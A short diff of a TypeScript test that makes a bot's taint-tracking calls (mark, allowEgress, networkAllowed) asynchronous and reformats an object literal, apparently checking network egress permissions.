     const h = await harness();
     env!.clock.set(1_000);
-    h.taint.mark(BOT, CONV);
-    h.taint.allowEgress(CONV, 'all', env!.clock.now() + 60_000);
-    const anyRun: RunIdentity = { runId: 'run_x', botId: BOT, conversationId: CONV, loopType: 'task' };
-    expect(h.taint.networkAllowed(anyRun)).toEqual({});
+    await h.taint.mark(BOT, CONV);
+    await h.taint.allowEgress(CONV, 'all', env!.clock.now() + 60_000);
+    const anyRun: RunIdentity = {
+      runId: 'run_x',
+      botId: BOT,
+      conversationId: CONV,
+      loopType: 'task',
+    };
+    expect(await h.taint.networkAllowed(anyRun)).toEqual({});
   });
 });
